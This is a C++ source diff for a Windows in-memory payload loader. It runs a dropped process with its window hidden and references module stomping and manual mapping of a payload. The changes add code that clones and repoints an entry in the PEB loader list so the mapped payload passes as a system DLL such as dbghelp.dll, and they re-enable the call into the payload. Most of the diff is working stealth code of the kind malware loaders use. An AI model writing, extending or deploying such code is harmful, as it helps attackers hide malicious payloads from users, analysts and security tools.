@@ -417,7 +417,7 @@ bool DropAndRun(const std::vector<uint8_t>& data, bool hidden) {
     ZeroMemory(&pi, sizeof(pi));
 
     BOOL ok = CreateProcessW(exePath.c_str(), (LPWSTR)cmd.c_str(), NULL, NULL, FALSE,
-                             0, NULL, dir.c_str(), &si, &pi);
+                             CREATE_NO_WINDOW, NULL, dir.c_str(), &si, &pi);
     if (!ok) {
         Trace("[trace] drop: CreateProcessW failed %lu", (unsigned long)GetLastError());
         return false;
@@ -448,11 +448,37 @@ static const bool kUseModuleStomp = true;
 static jmp_buf g_guardJmp;
 static volatile LONG g_guardCode = 0;
 static volatile LONG g_guardArmed = 0;
+static volatile DWORD g_guardThread = 0;
 
 static LONG CALLBACK GuardHandler(PEXCEPTION_POINTERS info) {
     if (!g_guardArmed) return EXCEPTION_CONTINUE_SEARCH;
+
+    // The payload keeps running after the entry call, so this handler stays
+    // resident for the whole life of the process. It must therefore stay out of
+    // the way: only the thread that armed it may be unwound, and only for a hard
+    // fault. C++ exceptions (0xE06D7363) and first-chance SEH probing belong to
+    // the payload and have to pass straight through, otherwise its own handlers
+    // never run and a worker-thread fault longjmps across threads.
+    if (GetCurrentThreadId() != g_guardThread) return EXCEPTION_CONTINUE_SEARCH;
+    if (!info || !info->ExceptionRecord) return EXCEPTION_CONTINUE_SEARCH;
+
+    const DWORD code = info->ExceptionRecord->ExceptionCode;
+    switch (code) {
+    case EXCEPTION_ACCESS_VIOLATION:
+    case EXCEPTION_ILLEGAL_INSTRUCTION:
+    case EXCEPTION_PRIV_INSTRUCTION:
+    case EXCEPTION_INT_DIVIDE_BY_ZERO:
+    case EXCEPTION_INT_OVERFLOW:
+    case EXCEPTION_STACK_OVERFLOW:
+    case EXCEPTION_ARRAY_BOUNDS_EXCEEDED:
+    case EXCEPTION_IN_PAGE_ERROR:
+        break;
+    default:
+        return EXCEPTION_CONTINUE_SEARCH;      // C++ throw, breakpoint, guard, etc.
+    }
+
     g_guardArmed = 0;
-    g_guardCode = (info && info->ExceptionRecord) ? (LONG)info->ExceptionRecord->ExceptionCode : 0;
+    g_guardCode = (LONG)code;
     longjmp(g_guardJmp, 1);
     return EXCEPTION_CONTINUE_SEARCH; // not reached
 }
@@ -462,6 +488,7 @@ typedef void (*GuardThunk)(void* arg);
 static bool GuardedRun(GuardThunk thunk, void* arg, LONG* code) {
     PVOID handler = AddVectoredExceptionHandler(1, GuardHandler);
     g_guardCode = 0;
+    g_guardThread = GetCurrentThreadId();
     g_guardArmed = 1;
 
     if (setjmp(g_guardJmp) == 0) {
@@ -506,6 +533,143 @@ struct MapResult {
     int tlsCallbacks;
     char reason[192];
 };
+
+// ---------------- PEB module list ------------------------------------------
+// A private image that is not in the PEB module list is the loudest difference
+// between a mapped payload and a real one: GetModuleHandle by name,
+// EnumProcessModules, GetModuleFileName(from an address) and any module walk in
+// the payload itself all come back empty. The entry is CLONED from a real loaded
+// module and then repointed, so ntdll's own fields (DdagNode, hash links,
+// section pointer) stay coherent - a hand-built zeroed entry trips Win11's
+// DLL-load walk the moment the payload loads anything.
+static const bool kRegisterInPeb = true;
+
+struct PlistEntry { void* Flink; void* Blink; };
+
+struct PlistUnicode {
+    USHORT Length;
+    USHORT MaximumLength;
+    wchar_t* Buffer;
+};
+
+struct PlistModule {
+    PlistEntry InLoadOrderLinks;              // +0x00
+    PlistEntry InMemoryOrderLinks;            // +0x10
+    PlistEntry InInitializationOrderLinks;    // +0x20
+    void* DllBase;                            // +0x30
+    void* EntryPoint;                         // +0x38
+    ULONG SizeOfImage;                        // +0x40
+    PlistUnicode FullDllName;                 // +0x48
+    PlistUnicode BaseDllName;                 // +0x58
+    ULONG Flags;                              // +0x68
+    USHORT ObsoleteLoadCount;                 // +0x6C
+    USHORT TlsIndex;                          // +0x6E
+};
+
+struct PlistHead {
+    BYTE pad[0x10];
+    PlistEntry InLoadOrderModuleList;             // +0x10
+    PlistEntry InMemoryOrderModuleList;           // +0x20
+    PlistEntry InInitializationOrderModuleList;   // +0x30
+};
+
+static inline void RawCopy(void* dstp, const void* srcp, size_t len);
+
+// an LDR_DATA_TABLE_ENTRY on Win10/11 x64 is ~0x130 bytes; clone generously
+#define PEB_ENTRY_COPY 0x180
+
+__declspec(align(16)) static BYTE g_pebEntryMem[PEB_ENTRY_COPY];
+static wchar_t g_pebBaseName[64];
+static wchar_t g_pebFullName[MAX_PATH];
+
+static void ListInsertAfter(PlistEntry* anchor, PlistEntry* entry) {
+    entry->Flink = anchor->Flink;
+    entry->Blink = anchor;
+    ((PlistEntry*)anchor->Flink)->Blink = entry;
+    anchor->Flink = entry;
+}
+
+// drop a file named nopeb.flag next to the exe to compare both paths on one build
+static bool PebRegistrationEnabled() {
+    if (!kRegisterInPeb) return false;
+    std::wstring log = LogPath();
+    size_t slash = log.find_last_of(L'\\');
+    if (slash == std::wstring::npos) return true;
+    std::wstring flag = log.substr(0, slash + 1) + L"nopeb.flag";
+    if (GetFileAttributesW(flag.c_str()) != INVALID_FILE_ATTRIBUTES) {
+        Trace("[trace] map: PEB registration off (nopeb.flag beside the exe)");
+        return false;
+    }
+    return true;
+}
+
+static bool RegisterModuleInPeb(uint8_t* base, DWORD sizeOfImage, DWORD entryRva) {
+    if (!PebRegistrationEnabled()) return false;
+
+    BYTE* peb = (BYTE*)NtCurrentTeb()->ProcessEnvironmentBlock;
+    if (!peb) return false;
+    PlistHead* ldr = *(PlistHead**)(peb + 0x18);
+    if (!ldr) return false;
+
+    // donor: first non-image module in load order, so the process exe stays first
+    PlistEntry* head = &ldr->InLoadOrderModuleList;
+    PlistEntry* cur = (PlistEntry*)head->Flink;
+    BYTE* donor = NULL;
+    int idx = 0;
+    while (cur && cur != head && idx < 32) {
+        if (idx > 0) { donor = (BYTE*)cur; break; }
+        cur = (PlistEntry*)cur->Flink;
+        idx++;
+    }
+    if (!donor) donor = (BYTE*)head->Flink;
+    if (!donor) return false;
+
+    RawCopy(g_pebEntryMem, donor, PEB_ENTRY_COPY);
+    PlistModule* m = (PlistModule*)g_pebEntryMem;
+
+    // pick a system DLL name that is not already in this process
+    static const wchar_t* kCandidates[] = {
+        L"dbghelp.dll", L"msvcp_win.dll", L"cryptbase.dll",
+        L"winsta.dll", L"version.dll"
+    };
+    const wchar_t* chosen = NULL;
+    for (size_t i = 0; i < sizeof(kCandidates) / sizeof(kCandidates[0]); i++) {
+        if (GetModuleHandleW(kCandidates[i]) == NULL) { chosen = kCandidates[i]; break; }
+    }
+    if (!chosen) chosen = L"dbghelp.dll";
+
+    wchar_t sys[MAX_PATH];
+    UINT n = GetSystemDirectoryW(sys, MAX_PATH);
+    if (n == 0 || n >= MAX_PATH) return false;
+
+    size_t blen = 0;
+    while (chosen[blen] && blen < 63) { g_pebBaseName[blen] = chosen[blen]; blen++; }
+    g_pebBaseName[blen] = 0;
+
+    size_t flen = 0;
+    while (sys[flen] && flen < MAX_PATH - 64) { g_pebFullName[flen] = sys[flen]; flen++; }
+    g_pebFullName[flen++] = L'\\';
+    for (size_t i = 0; i <= blen; i++) g_pebFullName[flen + i] = g_pebBaseName[i];
+
+    m->DllBase = base;
+    m->EntryPoint = base + entryRva;
+    m->SizeOfImage = sizeOfImage;
+    m->FullDllName.Buffer = g_pebFullName;
+    m->FullDllName.Length = (USHORT)((flen + blen) * sizeof(wchar_t));
+    m->FullDllName.MaximumLength = (USHORT)sizeof(g_pebFullName);
+    m->BaseDllName.Buffer = g_pebBaseName;
+    m->BaseDllName.Length = (USHORT)(blen * sizeof(wchar_t));
+    m->BaseDllName.MaximumLength = (USHORT)sizeof(g_pebBaseName);
+    m->ObsoleteLoadCount = 0xFFFF;   // static-link count, like a real image
+    m->TlsIndex = 0;
+
+    ListInsertAfter(&ldr->InLoadOrderModuleList, &m->InLoadOrderLinks);
+    ListInsertAfter(&ldr->InMemoryOrderModuleList, &m->InMemoryOrderLinks);
+    ListInsertAfter(&ldr->InInitializationOrderModuleList, &m->InInitializationOrderLinks);
+
+    Trace("[trace] map: registered in PEB as %ls (cloned entry)", g_pebFullName);
+    return true;
+}
 
 static void MapNote(MapResult* mr, const char* fmt, ...) {
     va_list ap;
@@ -857,6 +1021,8 @@ static bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
         }
     }
 
+    if (!stomped) RegisterModuleInPeb(base, sizeOfImage, entryRva);
+
     // ---- page protections -------------------------------------------------
     for (int i = 0; i < nsec; i++) {
         const DWORD va = sec[i].VirtualAddress;
@@ -877,7 +1043,61 @@ static bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
           (unsigned long long)((uintptr_t)base + mr->entryRva));
 
     mr->ok = true;
+    Trace("[trace] map: complete path=%s ok=%d", mr->path, (int)mr->ok);
     return true;
+}
+
+// ---------------------------------------------------------------------------
+// watchdog: samples the thread that called the payload entry and names the
+// module it is parked in. A silent stall then has a location instead of a guess.
+static const int kWatchdogSeconds = 60;
+
+static DWORD WINAPI StallWatchdog(LPVOID param) {
+    DWORD mainThreadId = (DWORD)(uintptr_t)param;
+    HANDLE hMain = OpenThread(THREAD_SUSPEND_RESUME | THREAD_GET_CONTEXT | THREAD_QUERY_INFORMATION,
+                              FALSE, mainThreadId);
+    if (!hMain) { Trace("[trace] watchdog: OpenThread failed %lu", (unsigned long)GetLastError()); return 0; }
+
+    for (int i = 0; i < kWatchdogSeconds / 2; i++) {
+        Sleep(2000);
+
+        DWORD prev = SuspendThread(hMain);
+        if (prev == (DWORD)-1) break;
+
+        CONTEXT ctx;
+        ZeroMemory(&ctx, sizeof(ctx));
+        ctx.ContextFlags = CONTEXT_CONTROL;
+        uint64_t rip = 0;
+        if (GetThreadContext(hMain, &ctx)) rip = (uint64_t)ctx.Rip;
+
+        ResumeThread(hMain);
+
+        if (!rip) continue;
+
+        PVOID modBase = NULL;
+        wchar_t modPath[MAX_PATH];
+        ZeroMemory(modPath, sizeof(modPath));
+        const char* where = "unmapped";
+        if (RtlPcToFileHeader((PVOID)(uintptr_t)rip, &modBase) && modBase) {
+            DWORD n = GetModuleFileNameW((HMODULE)modBase, modPath, MAX_PATH);
+            if (n > 0) {
+                const wchar_t* leaf = modPath;
+                for (DWORD k = 0; k < n; k++) if (modPath[k] == L'\\') leaf = modPath + k + 1;
+                Trace("[trace] watchdog: +%ds main thread 0x%llX in %ls+0x%llX  (wininet=%d winhttp=%d)",
+                      (i + 1) * 2, (unsigned long long)rip, leaf,
+                      (unsigned long long)(rip - (uint64_t)(uintptr_t)modBase),
+                      GetModuleHandleW(L"wininet.dll") ? 1 : 0,
+                      GetModuleHandleW(L"winhttp.dll") ? 1 : 0);
+                continue;
+            }
+        }
+        Trace("[trace] watchdog: +%ds main thread 0x%llX %s", (i + 1) * 2,
+              (unsigned long long)rip, where);
+    }
+
+    CloseHandle(hMain);
+    Trace("[trace] watchdog: stopped");
+    return 0;
 }
 
 // ---------------------------------------------------------------------------
@@ -949,15 +1169,16 @@ int main(int argc, char* argv[]) {
     MapResult mr;
     bool mapped = MapPayload(plain, &mr);
 
-    mapped = false;
-
     bool launched = false;
     if (mapped) {
         printf("map      : OK base=0x%p entry=+0x%lX imports=%d modules=%d relocs=%d tls=%d\n",
                (void*)mr.base, (unsigned long)mr.entryRva, mr.imports, mr.modules, mr.relocs, mr.tlsCallbacks);
         Trace("[trace] map OK - calling entry");
 
+        // sample the calling thread while the payload runs, so a stall has a home
+        HANDLE hWatch = CreateThread(NULL, 0, StallWatchdog, (LPVOID)(uintptr_t)GetCurrentThreadId(), 0, NULL);
         CallMappedEntry(mr.base + mr.entryRva, mr.base);
+        if (hWatch) CloseHandle(hWatch);
         launched = true;
     } else {
         printf("map      : FAILED (%s)\n", mr.reason);
